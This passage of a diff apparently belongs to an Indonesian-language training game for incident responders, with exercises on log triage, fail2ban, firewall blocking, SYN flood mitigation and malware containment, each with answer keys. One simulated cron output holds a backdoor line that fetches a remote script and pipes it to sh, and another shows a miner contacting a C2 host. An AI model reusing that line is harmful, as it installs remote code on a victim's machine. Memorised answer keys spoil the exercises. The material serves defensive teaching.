+    {"goal": "Cek status jail fail2ban untuk SSH.", "ok": {"type": "exact", "value": "fail2ban-client status sshd"}, "out": "Status for the jail: sshd\n|- Currently failed: 37\n|- Total failed: 412\n`- Currently banned: 0", "why": "fail2ban memantau log dan otomatis memblokir IP yang gagal login berulang kali.", "hint": "Format: fail2ban-client status sshd", "ans": "fail2ban-client status sshd"},
+    {"goal": "Ban IP {ip} lewat fail2ban.", "ok": {"type": "exact", "value": "fail2ban-client set sshd banip {ip}"}, "out": "{ip} banned", "why": "Perintah banip memasukkan IP ke daftar blokir jail secara manual, tanpa menunggu ambang gagal tercapai.", "hint": "Format: fail2ban-client set sshd banip {ip}", "ans": "fail2ban-client set sshd banip {ip}"}
    ]
   },
+  {
+   "title": "Pantau Log systemd",
+   "pre": null,
+   "summary": "journalctl menyatukan log layanan agar triase alert lebih cepat.",
+   "steps": [
+    {"goal": "Periksa log layanan sshd lewat journalctl.", "ok": {"type": "all", "items": [{"type": "prefix", "value": "journalctl "}, {"type": "contains", "value": "ssh"}]}, "out": "Dec 12 10:02:11 sshd[441]: Connection closed by authenticating user root {ip} [preauth]", "why": "journalctl -u ssh memfilter log khusus layanan SSH secara terstruktur.", "hint": "Contoh: journalctl -u ssh -n 20", "ans": "journalctl -u ssh -n 20"},
+    {"goal": "Blokir {ip} yang terlihat mencoba preauth berulang.", "ok": {"type": "block_ip"}, "out": "Rule ditambahkan: {ip} di-DROP.", "why": "Menghentikan IP agresif di firewall menjaga kapasitas daemon SSH.", "hint": "Format: iptables -A INPUT -s {ip} -j DROP", "ans": "iptables -A INPUT -s {ip} -j DROP"}
+   ]
+  }
+ ],
+ [
+  {
+   "title": "Verifikasi Bukti Sebelum Blokir",
+   "pre": null,
+   "summary": "Selalu hitung dan verifikasi bukti di log sebelum memutuskan blokir permanen.",
+   "steps": [
+    {"goal": "Hitung berapa kali {ip} muncul di /var/log/auth.log memakai grep -c.", "ok": {"type": "prefix", "value": "grep -c {ip} /var/log/"}, "out": "142", "why": "Jumlah kegagalan ratusan kali dari satu IP membedakan serangan dari salah ketik biasa.", "hint": "Format: grep -c {ip} /var/log/auth.log", "ans": "grep -c {ip} /var/log/auth.log"},
+    {"goal": "Bukti kuat terkonfirmasi. Blokir {ip} sekarang.", "ok": {"type": "block_ip"}, "out": "Rule ditambahkan: {ip} di-DROP.", "why": "Blokir berbasis bukti meminimalkan salah sasaran.", "hint": "Format: iptables -A INPUT -s {ip} -j DROP", "ans": "iptables -A INPUT -s {ip} -j DROP"}
+   ]
+  },
+  {
+   "title": "Periksa Status Seluruh Jail",
+   "pre": null,
+   "summary": "Mengetahui jail mana saja yang aktif memastikan tidak ada layanan yang luput dari proteksi.",
+   "steps": [
+    {"goal": "Lihat daftar seluruh jail fail2ban yang aktif.", "ok": {"type": "exact", "value": "fail2ban-client status"}, "out": "Status\n|- Number of jail: 2\n`- Jail list: sshd, nginx-http-auth", "why": "Memastikan proteksi log aktif baik untuk SSH maupun aplikasi web.", "hint": "Contoh: fail2ban-client status", "ans": "fail2ban-client status"},
+    {"goal": "Tambahkan {ip} ke ban list jail sshd.", "ok": {"type": "exact", "value": "fail2ban-client set sshd banip {ip}"}, "out": "{ip} banned", "why": "Penambahan manual mempercepat mitigasi sebelum batas percobaan tercapai.", "hint": "Format: fail2ban-client set sshd banip {ip}", "ans": "fail2ban-client set sshd banip {ip}"}
+   ]
+  }
+ ],
+ [
+  {
+   "title": "Gabungan Scan dan Auth",
+   "pre": null,
+   "summary": "Ketika dua jenis serangan muncul, periksa syslog dan auth.log bersamaan.",
+   "steps": [
+    {"goal": "Cari kemunculan {ip} di seluruh direktori /var/log/.", "ok": {"type": "prefix", "value": "grep {ip} /var/log/"}, "out": "syslog: SCAN dari {ip}\nauth.log: Failed password for admin from {ip} (64 kali)", "why": "Satu IP di dua log menandakan eskalasi dari pengintaian ke pembobolan.", "hint": "Format: grep {ip} /var/log/syslog", "ans": "grep {ip} /var/log/syslog"},
+    {"goal": "Hentikan {ip} melalui iptables atau ufw.", "ok": {"type": "block_ip"}, "out": "Rule ditambahkan: {ip} diblokir.", "why": "Blokir di perimeter langsung menutup dua serangan sekaligus.", "hint": "Format: iptables -A INPUT -s {ip} -j DROP", "ans": "iptables -A INPUT -s {ip} -j DROP"}
+   ]
+  },
+  {
+   "title": "Pantau Log Secara Real-Time",
+   "pre": null,
+   "summary": "Mengikuti baris log terbaru membantu melihat serangan saat sedang berlangsung.",
+   "steps": [
+    {"goal": "Tampilkan 30 baris terakhir /var/log/auth.log memakai tail.", "ok": {"type": "any", "items": [{"type": "exact", "value": "tail -n 30 /var/log/auth.log"}, {"type": "exact", "value": "tail -n30 /var/log/auth.log"}, {"type": "exact", "value": "tail -30 /var/log/auth.log"}]}, "out": "Failed password for root from {ip} (30 baris terakhir terus bertambah)", "why": "tail menampilkan kejadian paling mutakhir tanpa memuat seluruh arsip log.", "hint": "Contoh: tail -n 30 /var/log/auth.log", "ans": "tail -n 30 /var/log/auth.log"},
+    {"goal": "Blokir {ip} sebelum login berhasil ditebak.", "ok": {"type": "block_ip"}, "out": "Rule ditambahkan: {ip} diblokir.", "why": "Respon cepat menekan peluang keberhasilan brute force.", "hint": "Format: iptables -A INPUT -s {ip} -j DROP", "ans": "iptables -A INPUT -s {ip} -j DROP"}
+   ]
+  }
+ ],
+ [
+  {
+   "title": "Banjir Request",
+   "pre": null,
+   "summary": "Banjir request dikenali dari pola yang seragam. Rate limiting menjaga layanan tetap hidup.",
+   "steps": [
+    {"goal": "Lihat 20 baris terakhir access log web server.", "ok": {"type": "any", "items": [{"type": "exact", "value": "tail -n 20 /var/log/nginx/access.log"}, {"type": "exact", "value": "tail -n20 /var/log/nginx/access.log"}, {"type": "exact", "value": "tail -20 /var/log/nginx/access.log"}]}, "out": "203.0.113.7 GET / 200 12\n198.51.100.22 GET / 200 12\n192.0.2.91 GET / 200 12\n... (17 baris serupa: GET / identik dari puluhan IP)", "why": "Request identik dari banyak sumber dengan respons kecil adalah ciri banjir request, berbeda dari pengguna sah yang membuka halaman beragam.", "hint": "Contoh: tail -n 20 /var/log/nginx/access.log", "ans": "tail -n 20 /var/log/nginx/access.log"},
+    {"goal": "Batasi laju koneksi ke port 80 (rate limiting), misalnya 25 per detik.", "ok": {"type": "regex", "value": "^iptables -A INPUT -p tcp --dport 80 -m limit --limit [0-9]+/(s|sec|second)( --limit-burst [0-9]+)? -j ACCEPT$"}, "out": "Rule ditambahkan. Catatan: di sistem nyata perlu aturan DROP untuk sisa trafik di luar batas.", "why": "Rate limiting membatasi jumlah koneksi per detik sehingga layanan tetap bisa melayani pengguna sah.", "hint": "Format: iptables -A INPUT -p tcp --dport 80 -m limit --limit 25/s -j ACCEPT", "ans": "iptables -A INPUT -p tcp --dport 80 -m limit --limit 25/s -j ACCEPT"}
+   ]
+  },
+  {
+   "title": "Batas per IP",
+   "pre": null,
+   "summary": "Membatasi koneksi bersamaan per IP mencegah satu sumber menghabiskan kapasitas layanan.",
+   "steps": [
+    {"goal": "Hitung koneksi aktif ke port 80 untuk melihat apakah ada lonjakan.", "ok": {"type": "all", "items": [{"type": "regex", "value": "^(netstat|ss) "}, {"type": "contains", "value": ":80"}]}, "out": "4812", "why": "Ribuan koneksi aktif ke satu port dalam waktu singkat menandakan lonjakan yang tidak wajar.", "hint": "Contoh: netstat -an | grep :80 | wc -l", "ans": "netstat -an | grep :80 | wc -l"},
+    {"goal": "Batasi koneksi bersamaan per IP ke port 80 maksimal 20.", "ok": {"type": "regex", "value": "^iptables -A INPUT -p tcp( --syn)? --dport 80 -m connlimit --connlimit-above [0-9]+ -j (DROP|REJECT)$"}, "out": "Rule ditambahkan.", "why": "connlimit membatasi jumlah koneksi bersamaan per IP, sehingga satu sumber tidak bisa menguasai layanan.", "hint": "Format: iptables -A INPUT -p tcp --syn --dport 80 -m connlimit --connlimit-above 20 -j REJECT", "ans": "iptables -A INPUT -p tcp --syn --dport 80 -m connlimit --connlimit-above 20 -j REJECT"}
+   ]
+  }
+ ],
+ [
+  {
+   "title": "Lindungi dari SYN Flood",
+   "pre": null,
+   "summary": "Aktifkan SYN cookies dan periksa koneksi setengah terbuka saat banjir paket terjadi.",
+   "steps": [
+    {"goal": "Cek jumlah koneksi dalam status SYN_RECV memakai ss atau netstat.", "ok": {"type": "all", "items": [{"type": "regex", "value": "^(ss|netstat) "}, {"type": "contains", "value": "SYN"}]}, "out": "SYN-RECV 0 0 10.10.0.15:80 {ip}:54112\n... (2.410 koneksi SYN-RECV)", "why": "Lonjakan koneksi SYN_RECV menandakan server dibanjiri paket SYN tanpa ACK penutup.", "hint": "Contoh: ss -ant | grep SYN-RECV", "ans": "ss -ant | grep SYN-RECV"},
+    {"goal": "Aktifkan tcp_syncookies pada kernel melalui sysctl.", "ok": {"type": "exact", "value": "sysctl -w net.ipv4.tcp_syncookies=1"}, "out": "net.ipv4.tcp_syncookies = 1", "why": "SYN cookies menjaga server tetap mampu menerima koneksi warga sah saat terjadi SYN flood.", "hint": "Format: sysctl -w net.ipv4.tcp_syncookies=1", "ans": "sysctl -w net.ipv4.tcp_syncookies=1"}
+   ]
+  },
+  {
+   "title": "Uji Respons Portal",
+   "pre": null,
+   "summary": "Setelah mitigasi, pastikan layanan warga kembali merespons normal.",
+   "steps": [
+    {"goal": "Periksa status header HTTP dari http://localhost dengan curl -I.", "ok": {"type": "all", "items": [{"type": "prefix", "value": "curl "}, {"type": "contains", "value": "localhost"}]}, "out": "HTTP/1.1 200 OK\nServer: nginx\nContent-Type: text/html", "why": "curl -I menguji apakah web server kembali merespons cepat dengan kode 200 OK.", "hint": "Contoh: curl -I http://localhost", "ans": "curl -I http://localhost"},
+    {"goal": "Blokir alamat sumber utama banjir {ip} di firewall.", "ok": {"type": "block_ip"}, "out": "Rule ditambahkan: {ip} di-DROP.", "why": "Menghentikan pengirim banjir membebaskan kapasitas jaringan.", "hint": "Format: iptables -A INPUT -s {ip} -j DROP", "ans": "iptables -A INPUT -s {ip} -j DROP"}
+   ]
+  }
+ ],
+ [
+  {
+   "title": "Batasi Trafik HTTPS",
+   "pre": null,
+   "summary": "Layanan terenkripsi di port 443 juga memerlukan perlindungan batas koneksi.",
+   "steps": [
+    {"goal": "Periksa beban koneksi ke port 443 dengan ss atau netstat.", "ok": {"type": "all", "items": [{"type": "regex", "value": "^(ss|netstat) "}, {"type": "contains", "value": ":443"}]}, "out": "3940 koneksi aktif ke :443", "why": "Memantau port 443 memastikan serangan HTTPS flood tidak luput.", "hint": "Contoh: ss -an | grep :443 | wc -l", "ans": "ss -an | grep :443 | wc -l"},
+    {"goal": "Batasi koneksi bersamaan per IP ke port 443 maksimal 25.", "ok": {"type": "regex", "value": "^iptables -A INPUT -p tcp( --syn)? --dport 443 -m connlimit --connlimit-above [0-9]+ -j (DROP|REJECT)$"}, "out": "Rule ditambahkan untuk port 443.", "why": "connlimit melindungi worker HTTPS dari kelelahan koneksi.", "hint": "Format: iptables -A INPUT -p tcp --syn --dport 443 -m connlimit --connlimit-above 25 -j DROP", "ans": "iptables -A INPUT -p tcp --syn --dport 443 -m connlimit --connlimit-above 25 -j DROP"}
+   ]
+  },
+  {
+   "title": "Cek Kesehatan Web Server",
+   "pre": null,
+   "summary": "Pastikan daemon web server berjalan sehat saat menghadapi puncak trafik.",
+   "steps": [
+    {"goal": "Periksa status layanan nginx dengan systemctl.", "ok": {"type": "exact", "value": "systemctl status nginx"}, "out": "● nginx.service - A high performance web server\n   Active: active (running)", "why": "Memastikan proses web server tetap aktif sebelum menambah aturan filter.", "hint": "Format: systemctl status nginx", "ans": "systemctl status nginx"},
+    {"goal": "Blokir IP penyerang banjir {ip} di firewall.", "ok": {"type": "block_ip"}, "out": "Rule ditambahkan: {ip} diblokir.", "why": "Menurunkan beban dari sumber flood mempercepat pemulihan layanan.", "hint": "Format: iptables -A INPUT -s {ip} -j DROP", "ans": "iptables -A INPUT -s {ip} -j DROP"}
+   ]
+  }
+ ],
+ [
   {
    "title": "Salah Ban",
    "pre": "172.16",
    "summary": "Deteksi tidak sempurna. Selalu siapkan cara memulihkan pengguna sah yang terblokir.",
    "steps": [
-    {
-     "goal": "Seorang warga sah mengeluh tidak bisa masuk. Cek jail SSH untuk melihat siapa yang terblokir.",
-     "ok": {
-      "type": "exact",
-      "value": "fail2ban-client status sshd"
-     },
-     "out": "Status for the jail: sshd\n|- Currently failed: 3\n`- Currently banned: 1\n   `- Banned IP list: {ip}",
-     "why": "Memeriksa daftar ban memastikan siapa saja yang sedang diblokir sebelum bertindak.",
-     "hint": "Format: fail2ban-client status sshd",
-     "ans": "fail2ban-client status sshd"
-    },
-    {
-     "goal": "IP {ip} ternyata milik warga yang sah. Lepaskan blokirnya.",
-     "ok": {
-      "type": "exact",
-      "value": "fail2ban-client set sshd unbanip {ip}"
-     },
-     "out": "{ip} unbanned",
-     "why": "Blokir otomatis bisa salah sasaran (false positive). Unban cepat menjaga kepercayaan publik.",
-     "hint": "Format: fail2ban-client set sshd unbanip {ip}",
-     "ans": "fail2ban-client set sshd unbanip {ip}"
-    }
+    {"goal": "Seorang warga sah mengeluh tidak bisa masuk. Cek jail SSH untuk melihat siapa yang terblokir.", "ok": {"type": "exact", "value": "fail2ban-client status sshd"}, "out": "Status for the jail: sshd\n|- Currently failed: 3\n`- Currently banned: 1\n   `- Banned IP list: {ip}", "why": "Memeriksa daftar ban memastikan siapa saja yang sedang diblokir sebelum bertindak.", "hint": "Format: fail2ban-client status sshd", "ans": "fail2ban-client status sshd"},
+    {"goal": "IP {ip} ternyata milik warga yang sah. Lepaskan blokirnya.", "ok": {"type": "exact", "value": "fail2ban-client set sshd unbanip {ip}"}, "out": "{ip} unbanned", "why": "Blokir otomatis bisa salah sasaran (false positive). Unban cepat menjaga kepercayaan publik.", "hint": "Format: fail2ban-client set sshd unbanip {ip}", "ans": "fail2ban-client set sshd unbanip {ip}"}
+   ]
+  },
+  {
+   "title": "Top Talkers di Access Log",
+   "pre": null,
+   "summary": "Mengurutkan IP pengirim terbanyak di log web mengungkap botnet banjir HTTP.",
+   "steps": [
+    {"goal": "Ekstrak dan hitung IP pengirim terbanyak di /var/log/nginx/access.log memakai awk atau cut.", "ok": {"type": "all", "items": [{"type": "regex", "value": "^(awk|cut) "}, {"type": "contains", "value": "/var/log/nginx/access.log"}]}, "out": "  4820 {ip}\n    19 172.16.4.10\n    12 172.16.8.21", "why": "Ribuan request dari satu IP dibanding belasan request dari warga membuktikan pelakunya.", "hint": "Contoh: awk '{print $1}' /var/log/nginx/access.log | sort | uniq -c", "ans": "awk '{print $1}' /var/log/nginx/access.log | sort | uniq -c"},
+    {"goal": "Blokir IP botnet {ip} di firewall.", "ok": {"type": "block_ip"}, "out": "Rule ditambahkan: {ip} diblokir.", "why": "Blokir langsung menghentikan banjir dari IP teratas.", "hint": "Format: iptables -A INPUT -s {ip} -j DROP", "ans": "iptables -A INPUT -s {ip} -j DROP"}
+   ]
+  }
+ ],
+ [
+  {
+   "title": "Tangkap Paket Jaringan",
+   "pre": null,
+   "summary": "Packet capture memverifikasi pola serangan langsung di wire.",
+   "steps": [
+    {"goal": "Tangkap 20 paket pada port 80 memakai tcpdump.", "ok": {"type": "all", "items": [{"type": "prefix", "value": "tcpdump "}, {"type": "contains", "value": "80"}]}, "out": "10:15:01 IP {ip}.44120 > 10.10.0.15.80: Flags [S], seq 0, length 0\n... (20 paket SYN berturut-turut dari {ip})", "why": "tcpdump memastikan apakah paket benar-benar berupa serangan atau trafik HTTPS/HTTP normal.", "hint": "Contoh: tcpdump -i eth0 port 80 -c 20", "ans": "tcpdump -i eth0 port 80 -c 20"},
+    {"goal": "Blokir {ip} yang tertangkap melakukan SYN flood.", "ok": {"type": "block_ip"}, "out": "Rule ditambahkan: {ip} di-DROP.", "why": "Paket dari IP penyerang langsung dijatuhkan di perimeter.", "hint": "Format: iptables -A INPUT -s {ip} -j DROP", "ans": "iptables -A INPUT -s {ip} -j DROP"}
+   ]
+  },
+  {
+   "title": "Cari Status Error HTTP",
+   "pre": null,
+   "summary": "Lonjakan kode 401/403/503 di log membantu memisahkan brute force dari gangguan kapasitas.",
+   "steps": [
+    {"goal": "Cari respon error (misalnya 401 atau 503) di /var/log/nginx/access.log memakai grep.", "ok": {"type": "all", "items": [{"type": "prefix", "value": "grep "}, {"type": "contains", "value": "/var/log/nginx/access.log"}]}, "out": "{ip} POST /login 401 180\n{ip} POST /login 401 180\n... (310 baris 401 beruntun)", "why": "Kode 401 berulang pada /login menunjukkan brute force di aplikasi web.", "hint": "Contoh: grep 401 /var/log/nginx/access.log", "ans": "grep 401 /var/log/nginx/access.log"},
+    {"goal": "Blokir {ip} pelaku brute force aplikasi web.", "ok": {"type": "block_ip"}, "out": "Rule ditambahkan: {ip} diblokir.", "why": "Memblokir pelaku mengurangi beban otentikasi backend.", "hint": "Format: iptables -A INPUT -s {ip} -j DROP", "ans": "iptables -A INPUT -s {ip} -j DROP"}
+   ]
+  }
+ ],
+ [
+  {
+   "title": "Whitelist Layanan Kota",
+   "pre": "172.16",
+   "summary": "Pastikan subnet resmi dinas kota tidak terhambat saat mitigasi berlangsung.",
+   "steps": [
+    {"goal": "Periksa aturan UFW saat ini untuk memastikan tidak ada blokir terhadap subnet internal.", "ok": {"type": "any", "items": [{"type": "exact", "value": "ufw status"}, {"type": "exact", "value": "ufw status numbered"}]}, "out": "Status: active\n[1] Anywhere DENY IN {ip}", "why": "Audit aturan selalu mencegah pemblokiran layanan penting berlanjut.", "hint": "Contoh: ufw status numbered", "ans": "ufw status numbered"},
+    {"goal": "Izinkan kembali lalu lintas dari IP kantor pelayanan {ip} ke port 80 memakai UFW.", "ok": {"type": "any", "items": [{"type": "exact", "value": "ufw allow from {ip} to any port 80"}, {"type": "exact", "value": "ufw allow from {ip}"}]}, "out": "Rule added", "why": "Allowlist menjaga layanan kantor warga tetap lancar di tengah trafik Festival.", "hint": "Format: ufw allow from {ip}", "ans": "ufw allow from {ip}"}
+   ]
+  },
+  {
+   "title": "Audit Error Nginx",
+   "pre": null,
+   "summary": "Error log menunjukkan apakah rate limit bekerja atau worker kewalahan.",
+   "steps": [
+    {"goal": "Lihat 20 baris terakhir /var/log/nginx/error.log.", "ok": {"type": "any", "items": [{"type": "exact", "value": "tail -n 20 /var/log/nginx/error.log"}, {"type": "exact", "value": "tail -n20 /var/log/nginx/error.log"}, {"type": "exact", "value": "tail -20 /var/log/nginx/error.log"}]}, "out": "[error] limiting requests, excess: 20.4 by zone \"req_limit\", client: {ip}", "why": "Pesan 'limiting requests' membuktikan rate limiter web menahan banjir dari pelaku.", "hint": "Contoh: tail -n 20 /var/log/nginx/error.log", "ans": "tail -n 20 /var/log/nginx/error.log"},
+    {"goal": "Blokir permanen IP pelanggar berulang {ip} di firewall.", "ok": {"type": "block_ip"}, "out": "Rule ditambahkan: {ip} diblokir.", "why": "Kombinasi rate limiter aplikasi dan blokir firewall menghentikan pelaku secara tuntas.", "hint": "Format: iptables -A INPUT -s {ip} -j DROP", "ans": "iptables -A INPUT -s {ip} -j DROP"}
    ]
   }
  ],
@@ -374,27 +365,8 @@
    "pre": null,
    "summary": "Menghubungkan jejak satu IP di banyak log membuka rangkaian serangan bertahap.",
    "steps": [
-    {
-     "goal": "{ip} muncul di alert scan tadi. Cari jejaknya di semua log untuk melihat apakah ia melakukan hal lain.",
-     "ok": {
-      "type": "prefix",
-      "value": "grep {ip} /var/log/"
-     },
-     "out": "syslog    : SCAN terdeteksi dari {ip} (142 port berbeda)\nauth.log  : Failed password for admin from {ip} (87 kali)\naccess.log: {ip} GET / (900 request per menit)",
-     "why": "Satu IP yang muncul sebagai scan, lalu brute force, lalu banjir request menunjukkan serangan bertahap. Alert kecil perlu dikorelasikan.",
-     "hint": "Format: grep {ip} /var/log/syslog",
-     "ans": "grep {ip} /var/log/syslog"
-    },
-    {
-     "goal": "Blokir IP pelaku {ip} di firewall.",
-     "ok": {
-      "type": "block_ip"
-     },
-     "out": "Rule ditambahkan: semua paket dari {ip} di-DROP.",
-     "why": "Aturan DROP membuang semua paket dari IP itu tanpa membalas, sehingga pelaku tidak mendapat informasi apa pun.",
-     "hint": "Format: iptables -A INPUT -s {ip} -j DROP",
-     "ans": "iptables -A INPUT -s {ip} -j DROP"
-    }
+    {"goal": "{ip} muncul di alert scan tadi. Cari jejaknya di semua log untuk melihat apakah ia melakukan hal lain.", "ok": {"type": "prefix", "value": "grep {ip} /var/log/"}, "out": "syslog    : SCAN terdeteksi dari {ip} (142 port berbeda)\nauth.log  : Failed password for admin from {ip} (87 kali)\naccess.log: {ip} GET / (900 request per menit)", "why": "Satu IP yang muncul sebagai scan, lalu brute force, lalu banjir request menunjukkan serangan bertahap. Alert kecil perlu dikorelasikan.", "hint": "Format: grep {ip} /var/log/syslog", "ans": "grep {ip} /var/log/syslog"},
+    {"goal": "Blokir IP pelaku {ip} di firewall.", "ok": {"type": "block_ip"}, "out": "Rule ditambahkan: semua paket dari {ip} di-DROP.", "why": "Aturan DROP membuang semua paket dari IP itu tanpa membalas, sehingga pelaku tidak mendapat informasi apa pun.", "hint": "Format: iptables -A INPUT -s {ip} -j DROP", "ans": "iptables -A INPUT -s {ip} -j DROP"}
    ]
   },
   {
@@ -402,27 +374,168 @@
    "pre": null,
    "summary": "Frekuensi kemunculan satu IP di log membantu menilai seberapa serius ancamannya.",
    "steps": [
-    {
-     "goal": "Hitung berapa kali {ip} muncul di log autentikasi.",
-     "ok": {
-      "type": "prefix",
-      "value": "grep -c {ip} /var/log/"
-     },
-     "out": "87",
-     "why": "grep -c menghitung baris yang cocok. Ratusan kemunculan dalam waktu singkat adalah indikator kuat serangan.",
-     "hint": "Format: grep -c {ip} /var/log/auth.log",
-     "ans": "grep -c {ip} /var/log/auth.log"
-    },
-    {
-     "goal": "Blokir IP pelaku {ip} di firewall.",
-     "ok": {
-      "type": "block_ip"
-     },
-     "out": "Rule ditambahkan: semua paket dari {ip} di-DROP.",
-     "why": "Aturan DROP membuang semua paket dari IP itu tanpa membalas, sehingga pelaku tidak mendapat informasi apa pun.",
-     "hint": "Format: iptables -A INPUT -s {ip} -j DROP",
-     "ans": "iptables -A INPUT -s {ip} -j DROP"
-    }
+    {"goal": "Hitung berapa kali {ip} muncul di log autentikasi.", "ok": {"type": "prefix", "value": "grep -c {ip} /var/log/"}, "out": "87", "why": "grep -c menghitung baris yang cocok. Ratusan kemunculan dalam waktu singkat adalah indikator kuat serangan.", "hint": "Format: grep -c {ip} /var/log/auth.log", "ans": "grep -c {ip} /var/log/auth.log"},
+    {"goal": "Blokir IP pelaku {ip} di firewall.", "ok": {"type": "block_ip"}, "out": "Rule ditambahkan: semua paket dari {ip} di-DROP.", "why": "Aturan DROP membuang semua paket dari IP itu tanpa membalas, sehingga pelaku tidak mendapat informasi apa pun.", "hint": "Format: iptables -A INPUT -s {ip} -j DROP", "ans": "iptables -A INPUT -s {ip} -j DROP"}
+   ]
+  }
+ ],
+ [
+  {
+   "title": "Korelasi Lintas File Log",
+   "pre": null,
+   "summary": "Pencarian rekursif di /var/log menemukan semua layanan yang sempat disentuh aktor serangan.",
+   "steps": [
+    {"goal": "Cari {ip} secara rekursif di seluruh /var/log dengan grep -r.", "ok": {"type": "all", "items": [{"type": "prefix", "value": "grep -r"}, {"type": "contains", "value": "{ip}"}, {"type": "contains", "value": "/var/log"}]}, "out": "/var/log/syslog: SCAN {ip}\n/var/log/auth.log: Accepted publickey? No. Failed password from {ip}\n/var/log/nginx/access.log: {ip} GET /api/status", "why": "grep -r memetakan seluruh jejak aktor dalam satu perintah.", "hint": "Format: grep -r {ip} /var/log", "ans": "grep -r {ip} /var/log"},
+    {"goal": "Putus Kill Chain dengan memblokir {ip}.", "ok": {"type": "block_ip"}, "out": "Rule ditambahkan: {ip} di-DROP.", "why": "Memblokir aktor utama menghentikan tahapan serangan berikutnya.", "hint": "Format: iptables -A INPUT -s {ip} -j DROP", "ans": "iptables -A INPUT -s {ip} -j DROP"}
+   ]
+  },
+  {
+   "title": "Amankan Kembali Sebelum Pengalih",
+   "pre": null,
+   "summary": "Jangan terkecoh serangan pengalih; tutup akses di node inti terlebih dahulu.",
+   "steps": [
+    {"goal": "Periksa login berhasil terakhir menggunakan perintah last.", "ok": {"type": "any", "items": [{"type": "exact", "value": "last"}, {"type": "prefix", "value": "last "}]}, "out": "soc      pts/0  10.8.0.5     Sat Dec 12 08:50   still logged in\nadmin    pts/1  {ip}         Sat Dec 12 10:12 - 10:13  (mencurigakan!)", "why": "last memverifikasi apakah percobaan brute force sempat berhasil login.", "hint": "Contoh: last -n 10", "ans": "last -n 10"},
+    {"goal": "Blokir segera IP {ip} di firewall.", "ok": {"type": "block_ip"}, "out": "Rule ditambahkan: {ip} diblokir.", "why": "Pemblokiran segera memutus akses lanjutan.", "hint": "Format: iptables -A INPUT -s {ip} -j DROP", "ans": "iptables -A INPUT -s {ip} -j DROP"}
+   ]
+  }
+ ],
+ [
+  {
+   "title": "Lacak Akses Sukses Mencurigakan",
+   "pre": null,
+   "summary": "Konfirmasi apakah serangan berantai sempat membuka pintu masuk di auth.log.",
+   "steps": [
+    {"goal": "Cari kata kunci Accepted pada /var/log/auth.log.", "ok": {"type": "all", "items": [{"type": "prefix", "value": "grep "}, {"type": "contains", "value": "Accepted"}, {"type": "contains", "value": "/var/log/auth.log"}]}, "out": "Dec 12 10:15:20 sshd: Accepted password for backup from {ip}", "why": "Mencari login yang berhasil (Accepted) membantu menemukan akun mana yang disusupi.", "hint": "Format: grep Accepted /var/log/auth.log", "ans": "grep Accepted /var/log/auth.log"},
+    {"goal": "Blokir IP penyusup {ip} di firewall.", "ok": {"type": "block_ip"}, "out": "Rule ditambahkan: {ip} diblokir.", "why": "Memblokir IP mengisolasi akses luar ke server.", "hint": "Format: iptables -A INPUT -s {ip} -j DROP", "ans": "iptables -A INPUT -s {ip} -j DROP"}
+   ]
+  },
+  {
+   "title": "Ban di Semua Lapisan",
+   "pre": null,
+   "summary": "Pastikan pelaku Kill Chain diblokir baik di jail fail2ban maupun aturan firewall.",
+   "steps": [
+    {"goal": "Masukkan {ip} ke ban list jail sshd lewat fail2ban-client.", "ok": {"type": "exact", "value": "fail2ban-client set sshd banip {ip}"}, "out": "{ip} banned", "why": "fail2ban langsung mencatat dan memblokir pelaku.", "hint": "Format: fail2ban-client set sshd banip {ip}", "ans": "fail2ban-client set sshd banip {ip}"},
+    {"goal": "Tambahkan juga aturan DROP permanen untuk {ip} di iptables/ufw.", "ok": {"type": "block_ip"}, "out": "Rule ditambahkan: {ip} di-DROP.", "why": "Aturan eksplisit di firewall tetap berlaku walau durasi ban sementara berakhir.", "hint": "Format: iptables -A INPUT -s {ip} -j DROP", "ans": "iptables -A INPUT -s {ip} -j DROP"}
+   ]
+  }
+ ],
+ [
+  {
+   "title": "Deteksi Proses Asing",
+   "pre": null,
+   "summary": "Saat containment, identifikasi dan hentikan proses berbahaya yang berjalan di host.",
+   "steps": [
+    {"goal": "Tampilkan daftar seluruh proses yang sedang berjalan (pakai ps aux atau ps -ef).", "ok": {"type": "any", "items": [{"type": "exact", "value": "ps aux"}, {"type": "exact", "value": "ps -ef"}, {"type": "prefix", "value": "ps aux |"}, {"type": "prefix", "value": "ps -ef |"}]}, "out": "root  1012  0.1  nginx\nwww   4821 94.0  /tmp/.mantis_miner --c2 {ip}", "why": "ps aux mengungkap proses asing dengan penggunaan CPU tinggi atau path mencurigakan seperti /tmp/.", "hint": "Contoh: ps aux", "ans": "ps aux"},
+    {"goal": "Hentikan proses berbahaya dengan PID 4821 memakai kill.", "ok": {"type": "regex", "value": "^kill( -9| -KILL| -TERM)? 4821$"}, "out": "Proses 4821 dihentikan.", "why": "Menghentikan proses liar adalah langkah inti containment sebelum pembersihan berkas.", "hint": "Format: kill -9 4821", "ans": "kill -9 4821"}
+   ]
+  },
+  {
+   "title": "Periksa Koneksi Keluar C2",
+   "pre": null,
+   "summary": "Proses berbahaya sering membuka koneksi keluar ke server komando (C2).",
+   "steps": [
+    {"goal": "Periksa koneksi jaringan aktif yang sedang ESTABLISHED dengan ss atau netstat.", "ok": {"type": "all", "items": [{"type": "regex", "value": "^(ss|netstat) "}, {"type": "contains", "value": "ESTABLISHED"}]}, "out": "tcp ESTAB 10.10.0.15:49200 {ip}:4444", "why": "Koneksi keluar ke port tak wajar seperti 4444 menandakan saluran komando penyerang.", "hint": "Contoh: ss -tup | grep ESTABLISHED", "ans": "ss -tup | grep ESTABLISHED"},
+    {"goal": "Blokir IP C2 {ip} di firewall.", "ok": {"type": "block_ip"}, "out": "Rule ditambahkan: {ip} diblokir.", "why": "Memutus komunikasi ke C2 menghentikan kendali jarak jauh penyerang.", "hint": "Format: iptables -A INPUT -s {ip} -j DROP", "ans": "iptables -A INPUT -s {ip} -j DROP"}
+   ]
+  }
+ ],
+ [
+  {
+   "title": "Periksa Persistensi Cron",
+   "pre": null,
+   "summary": "Penyerang sering menanam tugas terjadwal (cron) agar dapat kembali masuk.",
+   "steps": [
+    {"goal": "Periksa daftar cron job pengguna saat ini (crontab -l) atau berkas /etc/crontab.", "ok": {"type": "any", "items": [{"type": "exact", "value": "crontab -l"}, {"type": "exact", "value": "cat /etc/crontab"}, {"type": "prefix", "value": "crontab -l "}]}, "out": "*/5 * * * * curl -s http://{ip}/payload.sh | sh  <- backdoor!", "why": "Cron job tersembunyi menjalankan ulang skrip berbahaya secara berkala.", "hint": "Contoh: crontab -l", "ans": "crontab -l"},
